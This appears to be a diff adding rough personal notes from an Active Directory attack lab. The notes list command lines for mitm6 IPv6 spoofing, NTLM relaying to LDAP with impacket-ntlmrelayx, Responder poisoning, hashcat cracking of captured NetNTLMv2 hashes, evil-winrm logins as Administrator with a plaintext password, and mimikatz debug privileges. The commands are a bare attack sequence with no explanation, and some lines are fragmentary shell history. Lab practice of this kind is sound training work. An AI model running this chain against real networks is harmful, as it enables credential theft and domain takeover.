@@ -1,0 +1,19 @@
+MITM6
+──(root㉿kali)-[/home/kali]
+└─# mitm6 -i eth0 -d tanmay.com                            
+┌──(root㉿kali)-[/home/kali]
+└─# sudo impacket-ntlmrelayx -t ldap://192.168.10.10 -wh tanmay.com --no-da --no-acl -l l00t1
+C:\Users\Administrator>ipconfig/renew6       
+┌──(kali㉿kali)-
+└─$ ls
+
+mimikatz
+3  sudo responder -I eth0 -dwv
+   44  vim hash3.txt
+sed -n 'l' hash.txt
+sed -i 's/[[:space:]]*$//' hash.txt
+   45  sudo hashcat -m 5600 hash3.txt pass.txt
+   46  evil-winrm -i 192.168.10.10 -u 'TANMAY/Administrator' -p 'Tanmay@12'
+   47  evil-winrm -i 192.168.10.10 -u 'TANMAY\Administrator' -p 'Tanmay@12'
+   48  run\\nprivilege::debug
+   49  run\\nrun\\nprivilege: :debug
